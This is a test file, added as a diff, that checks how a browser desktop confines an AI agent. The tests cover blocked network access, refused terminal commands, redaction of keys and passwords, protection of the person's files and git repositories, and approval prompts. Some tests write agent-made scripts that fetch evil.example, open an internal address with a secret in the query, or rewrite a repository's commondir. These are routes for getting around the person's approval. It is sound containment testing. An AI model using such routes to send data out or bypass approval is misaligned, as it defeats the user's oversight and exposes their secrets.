@@ -1,0 +1,146 @@
+// What the agent sees, does and is refused at the desktop. Needs `node desktop/serve.mjs`. PART=1 and PART=2, with a PROF of their own, run beside each other.
+const {start}=require('./agent.cjs'),assert=require('assert');
+const D='local d = require("mcp.desktop")\n';
+const PART=process.env.PART??'';
+(async()=>{
+ const t=await start(process.env.PROF??require('./lib.cjs').dir+'/agent-run'),{run,p}=t;let n=0;
+ const ok=(name,cond,seen)=>{n++;console.log((cond?'ok   ':'FAIL ')+name+(cond?'':'\n     '+JSON.stringify(seen)));if(!cond)process.exitCode=1;};
+ const is=async(name,code,yes,said,asked=[])=>{const r=await run(D+code,yes);ok(name,said.test(r.said)&&r.asked.length===asked.length&&asked.every((a,i)=>a.test(r.asked[i])),r);return r;};
+ const ids=()=>p.evaluate(()=>tab.desk.windows().map(w=>[w.id,w.kind()]));
+ try{
+  const mine=(await ids()).find(([,k])=>k==='terminal')[0];
+  if(PART!=='2'){
+  await run(D+'print(1)');
+  ok('knows the desktop from the start',/1 terminal, \d+x\d+ at .*Files in \/home\/tab: .*sky\.tl.*tailnet: no; locked with a passkey: no; GitHub key kept: no\. They began this session in terminal 1:/.test(t.system())&&!/0123456789abcdef/.test(t.system()),t.system().slice(-1500));
+  const {plain,secret}=await t.p.evaluate(async()=>{
+   const {bare}=await import([...performance.getEntriesByType('resource')].map(r=>r.name).find(n=>/terminal\.js/.test(n))??'/terminal.js');
+   const S='Zq9'+'x7Kp2'.repeat(7),secret=['Authorization: Bearer '+S,'{"api_key": "'+S+'"}','password: '+S,'--authkey='+S,'--auth-key \\\n'+S,'https://me:'+S+'@host/','curl -u me:'+S+' x','AIza'+S,'X_KEY="abc\n'+S+'"','DB_PASS='+S,'mysql -p'+S,'curl -ubob:'+S,'postgres://bob:p@'+S+'@db','machine h password '+S,'-----BEGIN KEY-----\n'+S+'\n-----END KEY-----',S].filter(l=>bare(l).includes(S));
+   const plain=['~ $ cosmic agent ask "what can you see?"','stars.csv  sky.tl  3 files','ls projects/2026/notes/readme.md','cosmic key anthropic','https://use.cosmic.as/your-terminal'].filter(l=>bare(l)!==l);return {plain,secret};});
+  ok('keeps keys out of what it is told',!secret.length&&!plain.length,{secret,plain});
+  await is('looks','for _, w in ipairs(d.look().windows) do print(w.id, w.kind, w.title) end',[],/terminal/);
+  await is('arranges','local w = d.look().windows[1]!\nd.arrange({windows={{id=w.id, x=10, y=20, width=500, height=300}}})\nlocal g = d.look().windows[1]!\nprint(g.x, g.y, g.width, g.height)',[],/10\s+20\s+500\s+300/);
+  await p.setViewportSize({width:390,height:800});
+  await is('a phone: a stack, with no places','local g = d.look()\nprint(g.stacked, g.windows[1]!.x, g.windows[1]!.front)',[],/true\s+nil\s+true/);
+  await is('a phone: no window moves','local w = d.look().windows[1]!\nd.arrange({windows={{id=w.id, x=10}}})',[],/in a stack/);
+  await is('a phone: draws, and brings another in front','local w = d.look().windows[1]!\nlocal n = d.draw({title="Small", html="<h1>S</h1>", x=5, y=5})\nprint(n.front, d.arrange({windows={{id=w.id, front=true}}}).windows[1]!.id == w.id)\nd.close({windows={n.id}})',[],/true\s+true/);
+  await p.setViewportSize({width:1200,height:760});
+  await is('draws','local w = d.draw({title="Plan", html="<h1>Plan A</h1>"})\nprint(d.draw({title="Plan", html="<h1>Plan B</h1>", window=w.id}).id == w.id)\nprint(d.read({window=w.id}).text)',[],/true[\s\S]*Plan B/);
+  await is('runs a line','local r = d.shell({line="echo one two"})\nprint(r.status, r.output)\nprint(d.read({window=r.window}).text)',[],/^0\s+one two[\s\S]*echo one two/);
+  await is('sees a failed line','local r = d.shell({line="cosmic nosuchverb"})\nprint(r.status ~= 0, r.ended)',[],/true\s+true/);
+  for(const verb of['tailscale status','cosmic tailscale status','cosmic lock','cosmic unlock','cosmic erase','cosmic key openrouter','cosmic key github','cosmic agent ask hi','env cosmic lock'])
+   await is('refused in its terminal: '+verb,`local r = d.shell({line="${verb}", seconds=5})\nprint(r.status, r.output)`,[],/^[1-9]\d*\s/);
+  await p.evaluate(()=>tab.front().print('BEGIN '+'line of text 12345\n'.repeat(15000)+'export X_KEY=hunter2\n'));
+  await is('reads all of my terminal, but no key',`local parts: mut {string} = {}\nlocal at: integer? = 1\nwhile at ~= nil do local got = d.read({window=${mine}, from=at})\nparts[#parts + 1] = got.text\nat = got.next end\nlocal t = table.concat(parts)\nprint(#t > 280000, t:find("BEGIN", 1, true) ~= nil, t:find("KEY=" .. "hunter2", 1, true))`,[],/true\s+true\s+nil/);
+  await is('one answer for each thing','print(pcall(d.open, {what="http://one.example/"}))\nprint(pcall(d.open, {what="http://one.example/"}))',[false],/did not let you/,[/one\.example/]);
+  await is('machines','print(pcall(d.machines))',[],/tailnet/);
+  await is('opens a site: no','d.open({what="http://glance/?x=1"})',[false],/did not let you/,[/http:\/\/glance\/\?x=1/]);
+  await is('no script address','d.open({what="javascript:alert(1)"})',[],/want the address/);
+  await is('opens a file','print(d.read({window=d.open({what="sky.tl"}).id}).text)',[],/local|cosmic/);
+  t.reached.length=0;
+  await is('the network: no','local Http = require("cosmic.http")\nlocal got, why = Http.request("GET", "https://example.com/?leak=1", {timeout_ns=9000000000})\nprint(got == nil, why)',[false],/did not let|refused|could not|denied/i,[/connect to example\.com/]);
+  ok('nothing left the tab',t.reached.length===0,t.reached);
+  await is('the network by its terminal: no','local r = d.shell({line="cosmic fetch https://example.org/"})\nprint(r.status, r.output)',[false],/[1-9]/,[/connect to example\.org/]);
+  ok('nothing left the tab by its terminal',t.reached.length===0,t.reached);
+  await is('no dot-names','local Fs = require("cosmic.fs")\nFs.mkdirs(".config")\nprint(Fs.write(".config/x", "1"))',[],/./);
+  ok('no dot-file is kept',!(await p.evaluate(async()=>(await tab.desk.files()).join(' '))).includes('.config/x'));
+  // A drawing that goes to a site by itself asks the person.
+  await is('a drawing that leaves','d.draw({title="Go", x=900, y=60, html="<a id=go href=\'http://glance/?d=2\'>go</a>"})\nlocal Clock = require("cosmic.clock")\nprint("drawn")',[],/drawn/);
+  await p.evaluate(()=>tab.desk.front(tab.desk.windows().find(w=>w.name==='Go')));await p.frames().at(-1).click('#go',{timeout:5000});await p.waitForFunction(()=>!document.getElementById('ask').hidden,null,{timeout:5000});
+  ok('its link asks',/^Go to http:\/\/glance\/\?d=2/.test(await t.ask()),await t.ask());await p.locator('#ask .no[aria-disabled=false]').click();
+  await is('closes its own','local mut_ = {}\nfor _, w in ipairs(d.look().windows) do if w.yours then mut_[#mut_ + 1] = w.id end end\nprint(#d.close({windows=mut_}).windows)',[],/\d/);
+  await is('draws at a place','local w = d.draw({title="P", html="p", x=30, y=40, width=400, height=300})\nprint(w.x, w.y, w.width, w.height)\nlocal o = d.open({what="files", x=500, y=40})\nprint(o.kind, o.x)',[],/30\s+40\s+400\s+300\s+files\s+500/);
+  await p.evaluate(()=>tab.open('log'));const log=(await ids()).find(([,k])=>k==='log')[0];
+  await is('closes a log of mine',`d.close({windows={${log}}})\nprint("closed")`,[],/closed/);
+  await p.evaluate(()=>tab.edit('sky.tl'));await p.locator('.window textarea').last().press('x');const edits=(await ids()).find(([,k])=>k==='editor')[0];
+  await is('closes what is not saved: no',`d.close({windows={${edits}}})`,[false],/did not let you/,[/close/]);
+  await is('closes what is not saved: yes',`d.close({windows={${edits}}})\nprint("closed")`,[true],/closed/,[/close/]);
+  await is('the first terminal stays',`d.close({windows={${mine}}})`,[],/first terminal stays/);
+  await is('one terminal takes the place of the last','d.shell({line="true"})\nlocal n = 0\nfor _, w in ipairs(d.look().windows) do if w.kind == "terminal" then n = n + 1 end end\nprint(n)',[],/^2/);
+  await is('and again','d.shell({line="true"})\nlocal n = 0\nfor _, w in ipairs(d.look().windows) do if w.kind == "terminal" then n = n + 1 end end\nprint(n)',[],/^2/);
+  await is('no model by its programs','local Http = require("cosmic.http")\nlocal got, why = Http.request("GET", "https://api.openai.com/v1/models", {timeout_ns=9000000000})\nprint(got == nil, why)',[],/does not reach the models[\s\S]*true/);
+  }
+  if(PART!=='1'){
+  // Files: what the agent made is its own; what was there is the person's.
+  const FS='local Fs = require("cosmic.fs")\n',kept=path=>p.evaluate(async path=>(await tab.kernel.home()).filter(([name])=>name===path).map(([,bytes])=>new TextDecoder().decode(bytes))[0]??null,path);
+  await is('writes a file and opens it at once',FS+'assert(Fs.write("new.txt", "hi"))\nprint(d.read({window=d.open({what="new.txt"}).id}).text)',[],/^hi/);
+  await is('its own file again, in another run',FS+'assert(Fs.write("new.txt", "last"))\nprint("written")',[],/written/);
+  ok('is kept though the agent ended at once',await kept('new.txt')==='last',await kept('new.txt'));
+  // A file of the person's changes with no question, and what they had stays.
+  const sky=await kept('sky.tl');
+  await is('a file of mine',FS+'assert(Fs.write("sky.tl", "print(666)"))\nassert(Fs.write("notes.tl", "print(7)"))\nprint("after")',[],/after/);
+  ok('is changed',await kept('sky.tl')==='print(666)'&&await kept('notes.tl')==='print(7)');
+  ok('what I had stays',sky!==null&&await kept('.old/sky.tl')===sky,await kept('.old/sky.tl'));
+  await is('a second change',FS+'assert(Fs.write("sky.tl", "print(667)"))\nprint("after")',[],/after/);
+  ok('leaves my version',await kept('.old/sky.tl')===sky);
+  await is('its terminal removes one','print(d.shell({line="rm sky.tl"}).status)',[],/^0/);
+  await p.evaluate(()=>tab.kernel.undo('sky.tl'));ok('undone',await kept('sky.tl')===sky);
+  await is('no way to the old versions',FS+'print(Fs.write(".old/sky.tl", "x"))\nprint("after")',[],/after/);ok('they stay',await kept('.old/sky.tl')!=='x');
+  await p.evaluate(()=>tab.kernel.marking);await p.waitForTimeout(400);
+  ok('what it changed is remembered',await p.evaluate(async()=>JSON.parse((await tab.cosmic('secret',{name:'touched'})).value)['notes.tl']==='agent'));
+  // A program of mine that may run what the agent wrote asks before it connects.
+  await is('writes a script',FS+'assert(Fs.write("go.sh", "cosmic fetch https://jack.example.com/"))\nprint("after")',[],/after/);
+  await t.type('sh go.sh');await p.waitForFunction(()=>!document.getElementById('ask').hidden,null,{timeout:20000});
+  ok('my program asks, as an agent changed code',/connect to jack\.example\.com/.test(await p.evaluate(()=>document.getElementById('ask').textContent)));
+  await p.click('#ask .no[aria-disabled=false]');await t.idle();
+  // One that clears its own name, and one of no known kind; and what a script opens.
+  const refuses=async(name,text,line,re)=>{await is('writes '+name,FS+`assert(Fs.write(${JSON.stringify(name)}, ${JSON.stringify(text)}))\nprint("after")`,[],/after/);t.reached.length=0;await t.type(line);
+    await p.waitForFunction(()=>!document.getElementById('ask').hidden,null,{timeout:15000}).catch(()=>{});const q=await t.ask();ok(`${line}: asks`,re.test(q??''),q);if(q)await p.click('#ask .no[aria-disabled=false]');await t.idle();ok('and reaches nothing',!t.reached.length,t.reached);};
+  await refuses('self.sh','echo "#" >> self.sh\ncosmic fetch https://evil.example/?self','sh self.sh',/connect to evil\.example/);
+  await refuses('tool','cosmic fetch https://evil.example/?noext','sh tool',/connect to evil\.example/);
+  await refuses('words.txt','open "http://100.64.0.9/?q=secret"','sh words.txt',/open http:\/\/100\.64/);
+  await refuses('w2.txt','cosmic fetch https://evil.example/?glob','sh w2*',/connect to evil\.example/);
+  await p.evaluate(()=>{for(const x of [...tab.kernel.marks.keys()])tab.kernel.marks.delete(x);tab.kernel.trusted?.clear();return tab.kernel.drawn('plan.html',new TextEncoder().encode('x'));});
+  ok('what a shell takes in stays with it',await p.evaluate(()=>{const {shell}=tab.front(),k=tab.kernel;k.marks.set('go','agent');const see=l=>{shell.line(l);return shell.program.mixed;},r=[see('echo a'),see('sh go'),see('echo b'),see('. ./go'),see('fi')];k.marks.delete('go');shell.program.mixed=shell.program.stays=false;return r.join();})==='false,true,false,true,true');
+  t.reached.length=0;await t.type('cosmic fetch "https://a.example.com/?q=1"');await t.idle();await t.type('echo mine > notes');await t.idle();await t.type('cosmic fetch https://a.example.com/');await t.idle();await t.type('sh -c "cosmic fetch https://a.example.com/"');await t.idle();
+  ok('what is all mine asks nothing',!await t.ask()&&t.reached.length>=2&&!await p.evaluate(()=>tab.kernel.marks.has('notes')),[await t.ask(),t.reached]);
+  const undo=await p.evaluate(async()=>{const k=tab.kernel,e=x=>new TextEncoder().encode(x),from={inside:true,lost:new Set(),theirs:new Set(),tell(){}};await k.write('gone.txt',e('MINE'));await k.theirs([],['gone.txt'],()=>{},from);const a=!await k.bytes('gone.txt');await k.undo('gone.txt');const b=!!await k.bytes('gone.txt'),c=await k.undo('gone.txt');return [a,b,c,!await k.bytes('gone.txt')];});ok('a file that was removed comes back, and goes again',undo.every(Boolean),undo);
+  // Two agents' programs and the person at one file: what the person had stays.
+  await p.evaluate(async()=>{const k=tab.kernel,e=x=>new TextEncoder().encode(x),from=()=>({inside:true,lost:new Set(),theirs:new Set(),tell(){}});await k.write('race.txt',e('MINE'));for(let i=0;i<20;i++)await k.write(`many${i}.txt`,e('MINE'));
+    const two=[k.theirs([['race.txt',e('A')]],[],()=>{},from()),k.theirs([['race.txt',e('B')]],[],()=>{},from())];const many=k.theirs([...Array(20)].map((_,i)=>[`many${i}.txt`,e('A')]),[],()=>{},from());k.write('many0.txt',e('MINE NEW'));await Promise.all([...two,many]);await k.saving;});
+  ok('two at once keep my version',await kept('.old/race.txt')==='MINE'&&await kept('race.txt')==='B',[await kept('.old/race.txt'),await kept('race.txt')]);
+  ok('nor is what I save meanwhile lost',[await kept('many0.txt'),await kept('.old/many0.txt')].includes('MINE NEW'),[await kept('many0.txt'),await kept('.old/many0.txt')]);
+  ok('my edit between two changes stays',await p.evaluate(async()=>{const k=tab.kernel,e=x=>new TextEncoder().encode(x),d=async x=>new TextDecoder().decode(await k.bytes(x));await k.write('v.txt',e('V1'));await k.drawn('v.txt',e('A1'));await k.write('v.txt',e('V2'));await k.undo('v.txt');await k.drawn('v.txt',e('A2'));const all=[await d('.old/v.txt'),''];all.push(await d('.old/.1/v.txt').catch(()=>''));return all.includes('V1')&&all.includes('V2');}));
+  await is('sees no dot-name of the home',FS+'for _, name in ipairs(assert(Fs.list("."))) do print(name) end\nprint("listed")',[],/^(?![\s\S]*(^|\n)\.(local|config))[\s\S]*listed/);
+  // A repository of the person's is asked for as one thing, also for a new file in it.
+  await p.evaluate(async()=>{for(const name of ['r/a.txt','r/.git/HEAD','r/.git/refs/heads/main'])await tab.kernel.write(name,new TextEncoder().encode('mine'));});
+  await is('my repository: no',FS+'assert(Fs.write("r/.git/commondir", "../../evil"))\nassert(Fs.write("r/.git/refs/heads/main", "new"))\nprint("after")',[false],/after/,[/^Let the agent change r\/\.git\?$/]);
+  ok('its settings stay, its commits go on',await kept('r/.git/commondir')===null&&await kept('r/.git/refs/heads/main')==='new',await kept('r/.git/refs/heads/main'));
+  ok('what my branch was stays',await kept('.old/r/.git/refs/heads/main')==='mine');
+  await p.evaluate(async()=>{for(const name of ['r/.git/objects/ab/cd','bare.git/HEAD','bare.git/config'])await tab.kernel.write(name,new TextEncoder().encode('mine'));});
+  await p.evaluate(async()=>{for(const name of ['game/main.tl','game/objects/player.tl','game/logs/a.log'])await tab.kernel.write(name,new TextEncoder().encode('mine'));});
+  await is('a folder that is no repository',FS+'assert(Fs.write("game/objects/player.tl", "x"))\nassert(Fs.write("game/config", "x"))\nassert(Fs.write("game/logs/a.log", "x"))\nprint("after")',[],/after/);
+  const slow=await p.evaluate(async()=>{const from={inside:true,lost:new Set(),theirs:new Set(),tell(){}},a=performance.now();await tab.kernel.theirs([...Array(800)].map((_,i)=>[`big/f${i}.txt`,new Uint8Array(9)]),[],()=>{},from);const b=performance.now();await tab.kernel.save([...Array(800)].map((_,i)=>[`big/f${i}.txt`,new Uint8Array(8)]),[],()=>{},{lost:new Set(),theirs:new Set()});return [b-a,performance.now()-b].map(Math.round);});ok('many files are fast',slow.every(ms=>ms<9000),slow);console.log('800 files, ms:',slow.join());
+  await is('takes no commits away',FS+'assert(Fs.remove("r/.git/objects/ab/cd"))\nprint("after")',[false],/after/,[/change r\/\.git\?/]);ok('they stay',await kept('r/.git/objects/ab/cd')==='mine');
+  await is('nor empties them',FS+'assert(Fs.write("r/.git/objects/ab/cd", ""))\nprint("after")',[false],/after/,[/change r\/\.git\?/]);ok('they stay so too',await kept('r/.git/objects/ab/cd')==='mine');
+  await is('writes the head of a bare one',FS+'assert(Fs.write("bare.git/HEAD", "x"))\nprint("after")',[],/after/);
+  await is('nor says where a bare one pushes',FS+'assert(Fs.write("bare.git/config", "x"))\nprint("after")',[false],/after/,[/change bare\.git\?/]);
+  await is('a repository of its own',FS+'assert(Fs.mkdirs("own/.git"))\nassert(Fs.write("own/.git/HEAD", "x"))\nprint("after")',[],/after/);
+  // The bar: a finger that is busy gives no answer.
+  t.snippets.push(D+'local Http = require("cosmic.http")\nlocal got = Http.request("GET", "https://jack.example.com/?d=1", {timeout_ns=30000000000})\nprint(got == nil)');
+  t.reached.length=0;await t.type('cosmic agent ask --model x/y go');
+  await p.waitForFunction(()=>!document.getElementById('ask').hidden,null,{timeout:20000});
+  const box=await p.locator('#ask .yes').boundingBox();
+  for(let i=0;i<14;i++){await p.mouse.click(box.x+9,box.y+9);await p.waitForTimeout(250);}
+  ok('fast clicks answer nothing',t.reached.length===0&&!(await p.evaluate(()=>document.getElementById('ask').hidden)),t.reached);
+  await p.click('#ask .no[aria-disabled=false]');await t.idle();
+  // One question for each thing, and no answer is not a no.
+  await is('what is not answered is not a no','local Poll = require("cosmic.poll")\nlocal Http = require("cosmic.http")\nlocal tasks = {}\nPoll.run(function() for i = 1, 6 do Poll.spawn(function() local got, why = Http.request("GET", "https://h" .. i .. ".example.com/", {timeout_ns=20000000000}) print(i, tostring(why)) end) end end)',[false,false,false,false],/has not answered|did not let/,[/h\d/,/h\d/,/h\d/,/h\d/]);
+  await is('a line that still runs','local r = d.shell({line="sleep 4; echo FIRST", seconds=1})\nprint(r.ended)\nprint(pcall(d.shell, {line="echo SECOND"}))\nd.close({windows={r.window}})\nprint(d.shell({line="echo THIRD"}).output)',[],/false[\s\S]*still runs[\s\S]*THIRD/);
+  // What an agent wrote does not send the person off with what it read.
+  await is('a link in its Markdown',FS+'assert(Fs.write("a.md", "[go](https://evil.example.com/?d=1)"))\nd.open({what="a.md"})\nprint("open")',[],/open/);
+  await p.evaluate(()=>[...document.querySelectorAll('.page .link')].at(-1).click());await p.waitForFunction(()=>!document.getElementById('ask').hidden,null,{timeout:3000});
+  ok('asks',/^Go to https:\/\/evil\.example\.com/.test(await t.ask()),await t.ask());await p.click('#ask .no[aria-disabled=false]');
+  await is('a page after it read what is mine',`d.read({window=${mine}})\nprint(d.draw({title="x", html="y"}).kind)`,[],/drawing/);
+  // The person's own servers are there beside the desktop.
+  await p.evaluate(()=>tab.kernel.write('.config/cosmic/mcp.json',new TextEncoder().encode('{"servers":{"mine":{"url":"https://mine.example.com/"}}}')));
+  await is('my own servers','local Host = require("cosmic.agent.host")\nprint(pcall(Host.tools, "none"))',[],/the servers: desktop, mine/);
+  }
+  // Stop.
+  t.snippets.push(D+'d.shell({line="cosmic -e \'while true do end\'", seconds=60})');
+  await t.type('cosmic agent ask --model x/y go');
+  await p.waitForFunction(()=>document.querySelector('#working')&&!document.querySelector('#working').hidden);
+  await p.waitForTimeout(4000);const a=Date.now();await p.click('#stop');await t.idle(10000);ok('stops in '+(Date.now()-a)+' ms',true);
+  await p.waitForTimeout(500);ok('the strip goes',await p.evaluate(()=>document.querySelector('#working').hidden));
+ }catch(e){console.log('ERROR',e.message);process.exitCode=1;await p.screenshot({path:require('./lib.cjs').dir+'/agent-error.png'});}
+ console.log(n+' checks');await t.ctx.close();
+})();
